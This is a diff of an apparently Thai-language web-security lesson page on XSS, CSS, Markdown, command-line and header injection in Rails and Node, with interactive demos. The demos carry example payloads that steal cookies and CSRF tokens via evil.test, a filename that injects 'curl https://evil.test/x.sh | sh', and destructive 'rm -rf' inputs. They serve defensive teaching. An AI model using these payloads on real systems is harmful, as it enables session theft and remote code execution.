@@ -36,7 +36,7 @@
 <link rel="apple-touch-icon" href="../apple-touch-icon.png">
 <link rel="manifest" href="../site.webmanifest">
 <meta name="theme-color" content="#f6f5f1">
-<link rel="stylesheet" href="../assets/site.css?v=9e0b4112e4">
+<link rel="stylesheet" href="../assets/site.css?v=87ace4bf5b">
 <script src="../assets/consent.js?v=037bb4728c"></script>
 </head>
 <body data-slug="04-xss-and-other-injection">
@@ -81,41 +81,37 @@
 <a href="22-additional-resources.html" title="แหล่งข้อมูลเพิ่มเติม">22·แหล่งข้อมูล</a>
 <span class="grp">| แบบสอบถาม:</span>
 <a href="q1-developer-survey.html" title="แบบสำรวจความปลอดภัยสำหรับนักพัฒนา">Q1·dev</a>
-<a href="q2-awareness-survey.html" title="แบบสำรวจความตระหนักรู้ภัยไซเบอร์">Q2·ทุกคน</a></nav></header>
+<a href="q2-awareness-survey.html" title="แบบสำรวจความตระหนักรู้ภัยไซเบอร์">Q2·ทุกคน</a></nav>
+<div class="topnav"><a class="tn-prev" href="03-unsafe-query-generation.html" title="03 การสร้าง query ที่ไม่ปลอดภัย"><i>◀</i><span>03 การสร้าง query ที่ไม่ปลอดภัย</span></a><a class="tn-next" href="05-authentication.html" title="05 การยืนยันตัวตน"><span>05 การยืนยันตัวตน</span><i>▶</i></a></div>
+
+</header>
   <main>
 <div class="col">
 <p class="prompt">guest@websec ~ % <b>man 04-xss-and-other-injection</b></p>
 <h1>04 · XSS and Other Injection</h1>
-<p class="lede">หัวข้อ 02 พูดถึง SQL ไปแล้ว บั๊กแบบเดียวกันเกิดได้ทุกที่ที่ข้อมูลถูกรันเป็นโค้ด: HTML และ JavaScript (XSS), CSS, Markdown, คำสั่ง shell และ HTTP header ทางแก้ขึ้นกับว่าข้อมูลไปตกอยู่ที่ไหนเสมอ</p>
-<div class="tldr">Escape ข้อมูลขาออกให้ตรงกับบริบทที่นำไปวางเสมอ ห้ามใช้ <code>raw</code> หรือ <code>html_safe</code> กับข้อความจากผู้ใช้ ตรวจลิงก์ให้ขึ้นต้นด้วย <code>http(s)://</code> และส่งอาร์กิวเมนต์คำสั่ง Shell เป็นอาเรย์แทนการต่อสตริง</div>
+<p class="lede">ทุกที่ที่ข้อมูลจากผู้ใช้ถูกตีความเป็น HTML, JS, CSS, Markdown, คำสั่ง shell หรือ HTTP header ล้วนเกิด injection ได้</p>
+<div class="tldr">Escape ข้อมูลขาออกให้ตรงบริบท ห้ามใช้ <code>raw</code>/<code>html_safe</code> กับข้อมูลผู้ใช้ ตรวจลิงก์ให้ขึ้นต้นด้วย <code>https?://</code> และส่งอาร์กิวเมนต์คำสั่ง shell เป็นอาเรย์</div>
 <div class="toc"><b>ในหน้านี้</b><ol>
 <li><a href="#lists">Allowlist เทียบกับ blocklist</a></li><li><a href="#xss">Cross-site scripting (XSS)</a></li><li><a href="#css">CSS injection</a></li><li><a href="#markup">Markup injection (Markdown, Textile…)</a></li><li><a href="#ajax">Injection ผ่าน Ajax / API response</a></li><li><a href="#cmd">Command-line injection</a></li><li><a href="#header">Header injection</a></li></ol></div>
 <h2 class="h-fix" id="lists">4.1 Allowlist เทียบกับ blocklist</h2>
-<p>ระบุสิ่งที่ <b>อนุญาต</b> เสมอ ไม่ใช่สิ่งที่ห้าม blocklist ต้องเดาการโจมตีทุกแบบในโลก ส่วน allowlist แค่บอกว่าอะไรปกติ</p>
-<ul>
-<li>บังคับล็อกอินทุกหน้าเป็นค่าเริ่มต้น แล้วค่อยระบุหน้าสาธารณะไม่กี่หน้า ไม่ใช่กลับกัน Rails: <code>before_action :require_login, except: [:index]</code></li>
-<li>อนุญาตแท็ก HTML ที่ปลอดภัยไม่กี่ตัว แทนการพยายามตัด <code>&lt;script&gt;</code> ออก</li>
-<li>อย่า "ซ่อม" input ที่ไม่ดี ให้ปฏิเสธไปเลย ตัด <code>&lt;script&gt;</code> ออกจาก <code>&lt;sc&lt;script&gt;ript&gt;</code> แล้วคุณจะได้ตัวใหม่</li>
-</ul>
+<div class="ig ig-vs">
+  <div class="bad"><b>✗ Blocklist (เปราะบาง)</b><ul><li>ต้องเดาการโจมตีทุกแบบ</li><li>ลบ <code>&lt;script&gt;</code> (โดนหลบด้วย <code>&lt;sc&lt;script&gt;ript&gt;</code>)</li><li>เปิด route สาธารณะเป็นค่าเริ่มต้น</li></ul></div>
+  <div class="ok"><b>✓ Allowlist (ปลอดภัย)</b><ul><li>ระบุเฉพาะสิ่งที่อนุญาต</li><li>อนุญาตแท็ก HTML ไม่กี่ตัวผ่าน sanitizer</li><li><code>before_action :require_login, except: [:index]</code></li></ul></div>
+</div>
 <div class="demo"><header><b>sim: payload ที่ซ่อมตัวเองได้</b><span>blocklist ที่ลบ &lt;script&gt;</span></header><div class="body">
 <label for="bl-in">input</label><input id="bl-in" type="text" value="&lt;sc&lt;script&gt;ript&gt;alert(1)&lt;/sc&lt;/script&gt;ript&gt;"/>
 <div class="grid2" style="margin-top:10px"><div class="box"><p class="cap r">blocklist: ลบ "&lt;script&gt;" / "&lt;/script&gt;" หนึ่งรอบ</p><div class="out" id="bl-a"></div></div><div class="box"><p class="cap g">allowlist: escape ทุกอย่าง ไม่อนุญาตอะไรเลย</p><div class="out" id="bl-b"></div></div></div>
 </div></div>
 <h2 class="h-danger" id="xss">4.2 Cross-site scripting (XSS)</h2>
-<p>XSS คือ JavaScript ของผู้โจมตีได้รันบนเว็บ <i>ของเรา</i> ในเบราว์เซอร์ของคนอื่น ทำได้ทุกอย่างที่ผู้ใช้คนนั้นทำได้ เป็นหนึ่งในบั๊กเว็บที่พบบ่อยที่สุด และชนะการป้องกัน CSRF ด้วย เพราะสคริปต์อ่าน CSRF token จากหน้าเว็บได้</p>
-<h3>ช่องทางเข้า</h3>
-<p>อะไรก็ตามที่ผู้ใช้มีส่วนกำหนดแล้วไปโผล่บนหน้า: ฟิลด์ฟอร์ม พารามิเตอร์ URL ชื่อไฟล์ แม้แต่ header ที่แสดงในหน้า admin มีสามแบบ:</p>
-<ul>
-<li><b>Stored</b>: ถูกบันทึกไว้ (เช่น ความคิดเห็น) แล้วรันกับทุกคนที่เปิดดู</li>
-<li><b>Reflected</b>: ซ่อนในลิงก์ รันกับใครก็ตามที่กด</li>
-<li><b>DOM-based</b>: JavaScript ของเราเองคัดลอก input ของผู้โจมตีลงในหน้า เซิร์ฟเวอร์จึงไม่เคยเห็น (อธิบายด้านล่าง)</li>
-</ul>
-<h3>สคริปต์ที่ถูกแทรกทำอะไรได้บ้าง</h3>
-<p><b>ขโมยคุกกี้</b> ถ้าไม่ได้ตั้ง <code>HttpOnly</code> และแม้ตั้งแล้ว สคริปต์ก็ยังทำงานในนามผู้ใช้ได้</p>
-<p><b>ปลอมหน้าเว็บ</b>: วางกล่องล็อกอินปลอมบนโดเมนจริงของเรา</p>
+<p>JS ของผู้โจมตีที่รันบน origin ของเราสามารถทำงานแทนเหยื่อ ขโมยคุกกี้ที่ไม่ใช่ <code>HttpOnly</code> ปลอมหน้าเว็บ และอ่าน CSRF token ได้</p>
+<div class="ig ig-grid">
+  <div class="ig-c r"><span class="ig-i">💾</span><b>Stored</b><small>เก็บใน DB (ความคิดเห็น) รันกับทุกคนที่เปิดดู</small></div>
+  <div class="ig-c y"><span class="ig-i">🔗</span><b>Reflected</b><small>อยู่ใน URL param รันกับคนที่คลิกลิงก์</small></div>
+  <div class="ig-c p"><span class="ig-i">🌐</span><b>DOM-based</b><small>JS ฝั่งเบราว์เซอร์เขียน URL/hash ลง DOM เซิร์ฟเวอร์ไม่เห็น</small></div>
+</div>
 <div class="anim" data-actors="Attacker|Rails app|Database|Victim's browser|evil.test" data-title="Stored XSS"><script type="application/json">[{"f": 0, "t": 1, "l": "comment: <img src=x onerror=…>", "k": "a", "c": "ผู้โจมตีโพสต์ความคิดเห็นที่มี HTML พร้อม event handler ของ JavaScript"}, {"f": 1, "t": 2, "l": "INSERT comment", "c": "การบันทึกไม่มีปัญหา อันตรายอยู่ที่วิธีแสดงผล"}, {"f": 3, "t": 1, "l": "GET /posts/7", "c": "ต่อมาผู้ใช้คนใดก็ตามเปิดดูโพสต์"}, {"f": 1, "t": 3, "l": "<%= raw comment.body %>", "k": "a", "c": "view ใช้ <code>raw<\/code> หรือ <code>html_safe<\/code> HTML จึงถูกส่งออกไปโดยไม่ escape"}, {"n": 3, "l": "onerror runs on our origin", "k": "a", "c": "เบราว์เซอร์รันสคริปต์เหมือนเราเขียนเอง: อ่านหน้าเว็บและเรียก API ของเราในนามเหยื่อได้"}, {"f": 3, "t": 4, "l": "GET /?c=document.cookie", "k": "a", "c": "payload คลาสสิก: ส่งคุกกี้หรือ token ให้ผู้โจมตี <code>HttpOnly<\/code> ซ่อนคุกกี้ session ได้ แต่ไม่ใช่ทุกอย่าง"}, {"n": 1, "l": "<%= comment.body %>  (default)", "k": "k", "c": "ด้วยการ escape ตามค่าเริ่มต้นของ Rails เบราว์เซอร์แสดงข้อความ <code>&lt;img src=x …&gt;<\/code> ตามตัวอักษร ไม่มีอะไรรัน"}]</script></div>
 <div class="demo"><header><b>sim: สนามทดลอง XSS</b><span>เบราว์เซอร์จะทำอะไรกับความคิดเห็นนี้</span></header><div class="body">
-<p class="hint">ลองพิมพ์ความคิดเห็นในฐานะผู้โจมตี เราจะแสดงว่าเบราว์เซอร์จะทำอะไรกับมัน โดยไม่รันจริง</p>
+<p class="hint">ลองพิมพ์ความคิดเห็นในฐานะผู้โจมตีเพื่อเทียบผลลัพธ์แบบ raw, escaped และ sanitized</p>
 <label for="xs-in">เนื้อหาความคิดเห็น</label><textarea id="xs-in">Nice post! &lt;img src=x onerror="fetch('https://evil.test/?c='+document.cookie)"&gt;</textarea>
 <div class="row" style="margin-top:8px"><span class="d">payloads:</span>
 <button class="btn" data-xs='Thanks, &lt;b&gt;very&lt;/b&gt; helpful! See &lt;a href="https://example.test"&gt;this&lt;/a&gt;.' type="button">harmless formatting</button>
@@ -134,13 +130,6 @@
 </div>
 </div></div>
 <h3>วิธีป้องกัน</h3>
-<ol>
-<li><b>escape ตอนแสดงผล</b> เทมเพลตทำให้อยู่แล้ว บั๊กมาจากช่องทางเลี่ยง: <code>raw</code>, <code>html_safe</code>, <code>innerHTML</code></li>
-<li><b>ให้ตรงบริบท</b> อย่าใส่ข้อมูลใน <code>&lt;script&gt;</code> หรือ <code>onclick</code> ให้ใช้ attribute <code>data-*</code></li>
-<li><b>ต้องรับ HTML จากผู้ใช้? sanitize ด้วยไลบรารี</b> (<code>sanitize</code> ของ Rails, DOMPurify) ห้ามใช้ regex</li>
-<li><b>ตรวจ URL</b> ว่าขึ้นต้นด้วย http(s)</li>
-<li><b>เพิ่ม CSP</b> เป็นตาข่ายรองรับ</li>
-</ol>
 <div class="code">
 <pre data-lang="rails">&lt;%= comment.body %&gt;                     <span class="ok">&lt;%# escaped automatically %&gt;</span>
 <span class="bad">&lt;%= raw comment.body %&gt;                 &lt;%# XSS %&gt;</span>
@@ -163,18 +152,17 @@ div.innerHTML = DOMPurify.sanitize(userHtml,
 
 <span class="c">// server templates (EJS): &lt;%= x %&gt; escapes, &lt;%- x %&gt; does NOT</span></pre>
 </div>
-<div class="rp partial"><code>&lt;%= %&gt;</code> escape ให้ ระวัง <code>raw</code>, <code>html_safe</code> และ <code>&lt;%==</code> ส่วน <code>link_to</code> ไม่บล็อก URL แบบ <code>javascript:</code> และ Rails ป้องกัน JS ที่เราเขียนเองไม่ได้ ลอง grep หา <code>html_safe</code> กับ <code>innerHTML</code></div>
+<div class="rp partial"><code>&lt;%= %&gt;</code> escape ให้ ระวัง <code>raw</code>, <code>html_safe</code>, <code>&lt;%==</code>, <code>innerHTML</code> และลิงก์ <code>javascript:</code> ใน <code>link_to</code></div>
+<div class="term" data-title="สแกนหาจุดเสี่ยง XSS ในโปรเจกต์" data-prompt="~ %"><script type="application/json">[{"c":"rg 'html_safe|raw\\(|<%==' app/views app/helpers","o":"app/views/comments/_comment.html.erb:4: <%= raw comment.body %>","n":"หา ERB ที่ปิดการ escape"},{"c":"rg 'innerHTML|outerHTML|insertAdjacentHTML' app/javascript","o":"app/javascript/welcome.js:9: el.innerHTML = location.hash","n":"หา DOM sink อันตราย"}]</script></div>
 <div class="tablewrap"><table><thead><tr><th>ตำแหน่งที่นำข้อมูลผู้ใช้ไปวาง</th><th>วิธีที่ปลอดภัย</th><th>กับดักที่พบบ่อย</th></tr></thead><tbody>
 <tr><td>ข้อความใน HTML ปกติ</td><td><code>&lt;%= text %&gt;</code> / <code>el.textContent = text</code></td><td><code>raw</code>, <code>html_safe</code>, <code>&lt;%==</code>, <code>innerHTML</code></td></tr>
 <tr><td>ค่าใน HTML attribute</td><td>ใส่เครื่องหมายคำพูดเสมอ: <code>title="&lt;%= text %&gt;"</code></td><td>ไม่ใส่เครื่องหมายคำพูด: <code>title=&lt;%= text %&gt;</code></td></tr>
-<tr><td>URL ในลิงก์หรือรูป (<code>href</code>, <code>src</code>)</td><td>ตรวจให้ขึ้นต้นด้วย <code>Ahttps?://</code> ก่อนแสดงผล</td><td><code>link_to "site", user.url</code> ยอมให้รัน <code>javascript:alert(1)</code> ได้</td></tr>
+<tr><td>URL ในลิงก์หรือรูป (<code>href</code>, <code>src</code>)</td><td>ตรวจให้ขึ้นต้นด้วย <code>\Ahttps?://</code> ก่อนแสดงผล</td><td><code>link_to "site", user.url</code> ยอมให้รัน <code>javascript:alert(1)</code> ได้</td></tr>
 <tr><td>ส่งค่าให้ JavaScript อ่าน</td><td>ฝากไว้ใน <code>data-*</code> attribute แล้วอ่านด้วย <code>dataset</code></td><td>แทรกค่าลงในแท็ก <code>&lt;script&gt;</code> หรือ <code>onclick="..."</code> ตรงๆ</td></tr>
 <tr><td>ข้อความที่มีแท็ก HTML (Rich text)</td><td>ใช้ <code>sanitize</code> แบบระบุแท็กที่อนุญาต หรือ DOMPurify</td><td>เขียน regex ลบแท็ก <code>&lt;script&gt;</code> เอง</td></tr>
 </tbody></table></div>
-<h3>กลเม็ดการพรางและการ encode</h3>
-<p>เบราว์เซอร์ใจกว้างมาก: ถอด entity ไม่สนตัวพิมพ์ รัน handler ได้บนแท็กหลายสิบแบบ ตัวกรองสตริงจึงพลาดเสมอ sanitizer จริงจะ parse HTML ก่อน</p>
-<h3>การ encode output ขึ้นกับบริบท</h3>
-<p>ไม่มีฟังก์ชัน "escape" ตัวเดียวที่ใช้ได้ทุกที่ การ encode ขึ้นกับว่าข้อมูลไปอยู่ <b>ตรงไหน</b> ลองดู:</p>
+<h3>การ encode ตามบริบท</h3>
+<p>การ encode ขึ้นกับว่าข้อมูลไปอยู่ <b>ตรงไหน</b> ห้ามแทรกข้อมูลผู้ใช้ลงใน <code>&lt;script&gt;</code>, <code>&lt;style&gt;</code>, event handler หรือ <code>eval()</code></p>
 <div class="demo"><header><b>sim: ค่าเดียว ห้าบริบท</b><span>เทมเพลตสร้างอะไร และปลอดภัยหรือไม่</span></header><div class="body">
 <label for="cx-in">ค่าที่ผู้ใช้ควบคุม</label><input id="cx-in" type="text" value='x" onmouseover="alert(1)'/>
 <div class="row" style="margin-top:8px"><span class="d">try:</span>
@@ -192,7 +180,7 @@ div.innerHTML = DOMPurify.sanitize(userHtml,
 &lt;div title="&lt;%= name %&gt;"&gt;                       <span class="c">&lt;%# quoted attribute: escaped. Always quote! %&gt;</span>
 &lt;%= tag.div data: { user: @user.as_json } %&gt;     <span class="ok">&lt;%# pass data to JS via data-* (JSON, escaped) %&gt;</span>
 &lt;a href="/search?q=&lt;%= ERB::Util.url_encode(q) %&gt;"&gt;   <span class="c">&lt;%# URL parameter: url-encode the value %&gt;</span>
-<span class="bad">&lt;script&gt;const n = "&lt;%= j name %&gt;"&lt;/script&gt;     &lt;%# works, but a fragile context: avoid %&gt;</span>
+<span class="bad">&lt;script&gt;const n = "&lt;%= j name %&gt;"&lt;/script&gt;     &lt;%# fragile context: avoid %&gt;</span>
 <span class="bad">&lt;div style="color: &lt;%= color %&gt;"&gt;                &lt;%# CSS: allowlist values only %&gt;</span></pre>
 <pre data-lang="node"><span class="c">// browser: pick the API that treats data as data</span>
 el.textContent = name;                          <span class="ok">// HTML body</span>
@@ -202,12 +190,10 @@ url.searchParams.set("q", q);                   <span class="ok">// URL paramete
 el.style.setProperty("color", allowedColors.includes(c) ? c : "black");  <span class="ok">// CSS via CSSOM + allowlist</span>
 <span class="bad">el.setAttribute("onclick", userCode);            // event handlers: never</span></pre>
 </div>
-<h3>บริบทที่การ encode ช่วยไม่ได้</h3>
-<p>บางที่ไม่ปลอดภัยสำหรับข้อมูลผู้ใช้ ไม่ว่าจะ encode อย่างไร: ใน <code>&lt;script&gt;</code>, <code>&lt;style&gt;</code>, event handler หรือ <code>eval()</code> ให้ใส่ข้อมูลใน data attribute แล้วอ่านจากตรงนั้น</p>
-<h3>DOM-based XSS: source และ sink</h3>
-<p>XSS บางแบบเกิดในเบราว์เซอร์ล้วนๆ: JS ของเราอ่าน URL แล้วเขียนลงหน้า ส่วนหลัง <code>#</code> ไม่เคยถึงเซิร์ฟเวอร์ การป้องกันฝั่งเซิร์ฟเวอร์จึงมองไม่เห็น</p>
-<div class="tablewrap"><table><thead><tr><th>source (ผู้โจมตีควบคุมได้)</th><th>sink อันตราย (parse หรือรันโค้ด)</th><th>sink ที่ปลอดภัย (ถือ input เป็นข้อความ)</th></tr></thead><tbody>
-<tr><td><code>location.hash</code>, <code>location.search</code>, <code>document.URL</code>, <code>document.referrer</code>, <code>window.name</code>, ข้อมูลจาก <code>postMessage</code>, <code>localStorage</code>, API response ที่มีเนื้อหาจากผู้ใช้</td><td><code>innerHTML</code>, <code>outerHTML</code>, <code>insertAdjacentHTML</code>, <code>document.write</code>, <code>eval</code>, <code>setTimeout(string)</code>, <code>new Function</code>, <code>el.href/src = "javascript:…"</code>, jQuery <code>$(html)</code> / <code>.html()</code>, <code>createElement(userTag)</code></td><td><code>textContent</code>, <code>insertAdjacentText</code>, <code>createTextNode</code>, <code>value</code>, <code>className</code>, <code>setAttribute</code> ที่ชื่อ attribute คงที่และไม่ใช่ event</td></tr>
+<h3>DOM-based XSS และ Trusted Types</h3>
+<p>JS ฝั่งเบราว์เซอร์ที่อ่าน URL fragment (<code>#...</code>) ไม่ส่งค่าไปเซิร์ฟเวอร์ ให้ใช้ safe sink (<code>textContent</code>) และเปิด <b>Trusted Types</b> ผ่าน CSP</p>
+<div class="tablewrap"><table><thead><tr><th>source (ผู้โจมตีควบคุมได้)</th><th>sink อันตราย</th><th>sink ที่ปลอดภัย</th></tr></thead><tbody>
+<tr><td><code>location.hash</code>, <code>location.search</code>, <code>document.URL</code>, <code>window.name</code>, <code>postMessage</code>, <code>localStorage</code></td><td><code>innerHTML</code>, <code>outerHTML</code>, <code>insertAdjacentHTML</code>, <code>document.write</code>, <code>eval</code>, <code>setTimeout(str)</code>, <code>el.href = "javascript:…"</code></td><td><code>textContent</code>, <code>insertAdjacentText</code>, <code>createTextNode</code>, <code>value</code>, <code>setAttribute</code> (ชื่อ attribute คงที่และไม่ใช่ event)</td></tr>
 </tbody></table></div>
 <div class="anim" data-actors="Attacker|Victim's browser|app.example.com" data-title="DOM-based XSS"><script type="application/json">[{"f": 0, "t": 1, "l": "link: app.example.com/welcome#<img src=x onerror=…>", "k": "a", "c": "payload อยู่ใน fragment หลังเครื่องหมาย <code>#<\/code>"}, {"f": 1, "t": 2, "l": "GET /welcome  (fragment NOT sent)", "c": "เบราว์เซอร์ไม่เคยส่ง fragment log ของเซิร์ฟเวอร์จึงเห็นเป็น request ปกติ"}, {"f": 2, "t": 1, "l": "static HTML + welcome.js", "c": "response ของเซิร์ฟเวอร์เหมือนกันสำหรับทุกคน และ escape ครบถ้วน"}, {"n": 1, "l": "el.innerHTML = 'Hi ' + location.hash.slice(1)", "k": "a", "c": "JavaScript ของเราเองคัดลอก fragment ลงใน <code>innerHTML<\/code>: source → sink อันตราย"}, {"n": 1, "l": "onerror runs on app.example.com", "k": "a", "c": "<b>XSS<\/b> โดยที่การป้องกันฝั่งเซิร์ฟเวอร์ไม่มีอะไรให้จับ"}, {"n": 1, "l": "fix: el.textContent = …  or Trusted Types", "k": "k", "c": "sink ที่ปลอดภัยแสดงข้อความตามตัวอักษร Trusted Types ทำให้เบราว์เซอร์ปฏิเสธสตริงธรรมดาใน <code>innerHTML<\/code>"}]</script></div>
 <div class="demo"><header><b>sim: source → sink</b><span>โค้ดหน้าเว็บที่อ่าน location.hash</span></header><div class="body">
@@ -216,8 +202,6 @@ el.style.setProperty("color", allowedColors.includes(c) ? c : "black");  <span c
 <div class="box"><p class="cap r">el.innerHTML = "Hi " + hash</p><div class="out" id="dom-a"></div></div>
 <div class="box"><p class="cap g">el.textContent = "Hi " + hash</p><div class="out" id="dom-b"></div></div>
 </div></div></div>
-<h3>Trusted Types</h3>
-<p>เปิดผ่าน CSP แล้วเบราว์เซอร์จะไม่รับสตริงธรรมดาใน <code>innerHTML</code> เข้าได้เฉพาะสิ่งที่ผ่าน policy ที่เราอนุมัติ (เช่น DOMPurify)</p>
 <div class="code">
 <pre data-lang="rails"><span class="c"># config/initializers/content_security_policy.rb</span>
 policy.require_trusted_types_for :script
@@ -229,27 +213,9 @@ const policy = trustedTypes.createPolicy("dompurify", {
 el.innerHTML = policy.createHTML(userHtml);   <span class="ok">// allowed</span>
 <span class="bad">el.innerHTML = userHtml;                      // TypeError: requires TrustedHTML</span></pre>
 </div>
-<h3>รูปแบบที่ควรหลีกเลี่ยง (anti-pattern)</h3>
-<ul>
-<li><b>พึ่ง CSP อย่างเดียว</b> มันคือตาข่ายรองรับ ไม่ใช่ทางแก้</li>
-<li><b>"ทำความสะอาด" input ทั้งหมดตอนบันทึก</b> ผิดบริบท encode ซ้ำ และพลาด XSS ที่เกิดในเบราว์เซอร์ ให้ escape ตอนแสดงผลแทน</li>
-<li><b>เชื่อ WAF</b> มีไว้เสริมได้ แต่ไม่ใช่ทางแก้</li>
-<li><b>แก้ HTML หลัง sanitize</b> ให้ sanitize เป็นขั้นสุดท้าย</li>
-</ul>
-<h3>ตัวอย่างจากโลกใต้ดิน</h3>
-<p>สองเหตุการณ์ที่โด่งดัง:</p>
-<ul>
-<li><b>หนอน Yahoo! Mail (2006)</b>: อีเมลที่ส่งตัวเองไปหาทุกคนในรายชื่อเมื่อเปิดอ่าน ตัวกรองลบส่วนอันตรายรอบเดียว ซึ่งกลับประกอบมันขึ้นใหม่</li>
-<li><b>หนอน MySpace "Samy" (2005)</b>: ติดโปรไฟล์กว่าล้านโปรไฟล์ในราว 20 ชั่วโมง ด้วยสคริปต์ที่ซ่อนใน CSS</li>
-</ul>
+<p><b>หลีกเลี่ยง:</b> พึ่ง CSP/WAF อย่างเดียว, sanitize ตอนบันทึกแทนตอนแสดงผล หรือแก้ HTML หลัง sanitize</p>
 <h2 class="h-danger" id="css">4.3 CSS injection</h2>
-<p>การให้ผู้ใช้วาง CSS ดิบมีความเสี่ยง แม้ CSS จะไม่ใช่โค้ด:</p>
-<ul>
-
-<li>มัน <b>ทำข้อมูลรั่ว</b> ได้ทีละตัวอักษร ผ่าน selector และ URL พื้นหลัง</li>
-<li>มัน <b>ปลอมหน้าเว็บ</b> ได้: ซ่อนของ หรือซ้อนหน้าล็อกอินปลอม</li>
-</ul>
-<p>ทางแก้: ให้ตัวเลือก (ตัวเลือกสี รายการฟอนต์) แล้วสร้าง CSS เอง</p>
+<p>CSS ดิบจากผู้ใช้สามารถดึงข้อมูลผ่าน attribute selector + background URL หรือซ้อนหน้าล็อกอินปลอมได้ ให้เลือกจากตัวเลือกที่กำหนดแล้วสร้าง CSS เอง</p>
 <div class="demo"><header><b>sim: ธีมโปรไฟล์ผู้ใช้</b><span>CSS ดิบเทียบกับ CSS ที่สร้างให้</span></header><div class="body">
 <div class="grid2">
 <div class="box"><p class="cap r">"วาง CSS ของคุณ"</p><textarea id="css-raw" rows="5">input[name=csrf][value^="a"] { background: url(https://evil.test/leak?c=a) }
@@ -262,7 +228,7 @@ body::after { content: "Session expired. Re-enter password below"; position: fix
 </div>
 </div></div>
 <h2 class="h-danger" id="markup">4.4 Markup injection (Markdown, Textile, BBCode)</h2>
-<p>Markdown renderer ส่วนใหญ่ปล่อย HTML ดิบผ่าน และแปลง <code>[x](javascript:…)</code> เป็นลิงก์ที่ใช้ได้ ให้ render Markdown <b>แล้วค่อย</b> sanitize HTML</p>
+<p>ตัวแปลง Markdown มักปล่อย HTML ดิบและลิงก์ <code>[x](javascript:…)</code> ผ่าน ให้ render Markdown ก่อน <b>แล้วค่อย</b> sanitize HTML</p>
 <div class="demo"><header><b>sim: Markdown renderer</b><span>renderer ตัวจิ๋ว: **ตัวหนา**, [ลิงก์](url), HTML ดิบ</span></header><div class="body">
 <label for="md-in">markdown</label><textarea id="md-in" rows="3">**Hello!** Check out [my site](javascript:fetch('//evil.test?c='+document.cookie)) and &lt;img src=x onerror=alert(1)&gt;</textarea>
 <div class="row" style="margin-top:8px"><label><input id="md-nohtml" type="checkbox"/> ตัวเลือกของ renderer: ปิด HTML ดิบ</label><label><input id="md-san" type="checkbox"/> sanitize ผลลัพธ์ด้วย allowlist</label></div>
@@ -277,9 +243,9 @@ safe = Rails::HTML5::SafeListSanitizer.new.sanitize(html)   <span class="c"># re
 import DOMPurify from "isomorphic-dompurify";
 const html = DOMPurify.sanitize(marked.parse(userMarkdown));   <span class="ok">// render, then sanitize</span></pre>
 </div>
-<div class="rp partial">ใช้ <code>sanitize</code> กับผลลัพธ์ของ Markdown Action Text sanitize ให้แล้ว อย่าเปิดตัวเลือก HTML ดิบใน gem Markdown</div>
+<div class="rp partial">ใช้ <code>sanitize</code> กับผลลัพธ์ Markdown (Action Text ทำให้แล้ว) และอย่าเปิดตัวเลือก HTML ดิบ</div>
 <h2 class="h-danger" id="ajax">4.5 Injection ผ่าน Ajax / API response</h2>
-<p>XSS แอบเข้ามาตรงที่ไม่ได้ใช้เทมเพลต: endpoint ที่สร้าง HTML ด้วยการต่อสตริง หรือ JS ที่เอาข้อมูลจาก API ใส่ <code>innerHTML</code></p>
+<p>ห้ามต่อสตริง HTML ใน controller หรือยัดข้อมูล API ลง <code>innerHTML</code>—ให้ render partial หรือคืน JSON แล้วใช้ <code>textContent</code></p>
 <div class="code">
 <pre data-lang="rails"><span class="bad"># hand-built HTML string: no escaping happens here</span>
 render html: "&lt;li&gt;#{user.display_name}&lt;/li&gt;".html_safe
@@ -300,8 +266,7 @@ list.append(li);</pre>
 </div>
 <div class="rp partial"><code>render json:</code> ปลอดภัย แต่ <code>render html:</code> ที่แทรกสตริงไม่ปลอดภัย</div>
 <h2 class="h-danger" id="cmd">4.6 Command-line injection</h2>
-<p>ถ้าสร้างคำสั่ง shell เป็นสตริงเดียว shell จะอ่าน <code>;</code>, <code>|</code> และ <code>$( )</code> ว่า "รันอย่างอื่นต่อ" <code>photo.jpg; rm -rf /</code> คือสองคำสั่ง</p>
-<p>ทางแก้: <b>ไม่ผ่าน shell</b> ส่งโปรแกรมกับอาร์กิวเมนต์แยกกัน</p>
+<p>คำสั่งแบบสตริงเดียวจะผ่าน <code>/bin/sh</code> ซึ่งตีความ <code>;</code>, <code>|</code> และ <code>$()</code> เป็นคำสั่งเพิ่ม ให้ข้าม shell ด้วยการส่งอาร์กิวเมนต์เป็นอาเรย์ (และใส่ <code>--</code> ก่อนชื่อไฟล์จากผู้ใช้เพื่อกัน option injection)</p>
 <div class="demo"><header><b>sim: ตัวสร้างภาพย่อ</b><span>shell จะแยกคำสั่งอย่างไร</span></header><div class="body">
 <label for="cm-in">ชื่อไฟล์ที่อัปโหลด</label><input id="cm-in" type="text" value="cat.jpg; curl https://evil.test/x.sh | sh"/>
 <div class="row" style="margin-top:8px"><span class="d">try:</span><button class="btn" data-cm="cat.jpg" type="button">cat.jpg</button><button class="btn" data-cm="cat.jpg; curl https://evil.test/x.sh | sh" type="button">; curl | sh</button><button class="btn" data-cm="$(cat /etc/passwd).jpg" type="button">$( )</button><button class="btn" data-cm="a.jpg &amp;&amp; rm -rf ~" type="button">&amp;&amp; rm</button><button class="btn" data-cm="--help" type="button">--help (option injection)</button></div>
@@ -313,34 +278,25 @@ list.append(li);</pre>
 <div class="code">
 <pre data-lang="rails"><span class="bad">system("convert #{name} -resize 200 thumb.png")   # one string → /bin/sh</span>
 <span class="bad">`convert #{name}`  /  %x(convert #{name})  /  open("| #{cmd}")   # shell</span>
-<span class="ok">system("convert", name, "-resize", "200", "thumb.png")       # argv, no shell</span>
-<span class="ok">out, status = Open3.capture2e("convert", name, "-resize", "200", "thumb.png")</span>
-File.open(path)        <span class="c"># not Kernel#open(path), which runs "| cmd"</span></pre>
+<span class="ok">system("convert", "--", name, "-resize", "200", "thumb.png")     # argv, no shell</span>
+<span class="ok">out, status = Open3.capture2e("convert", "--", name, "-resize", "200", "thumb.png")</span>
+File.open(path)        <span class="c"># always File.open, never Kernel#open(path)</span></pre>
 <pre data-lang="node">const { execFile } = require("node:child_process");
-<span class="bad">exec(`convert ${name} -resize 200 thumb.png`);           // shell parses name</span>
-<span class="ok">execFile("convert", [name, "-resize", "200", "thumb.png"], cb);  // no shell</span>
+<span class="bad">exec(`convert ${name} -resize 200 thumb.png`);                   // shell parses name</span>
+<span class="ok">execFile("convert", ["--", name, "-resize", "200", "thumb.png"], cb); // no shell</span>
 <span class="c">// also unsafe: spawn(cmd, { shell: true }), execSync(string)</span></pre>
 </div>
-<div class="rp no"><code>system("convert", name)</code> ปลอดภัย แต่ <code>system("convert #{name}")</code>, backtick และ <code>%x()</code> ไม่ปลอดภัย</div>
-<h3>ตัวแอบแฝง: <code>Kernel#open</code></h3>
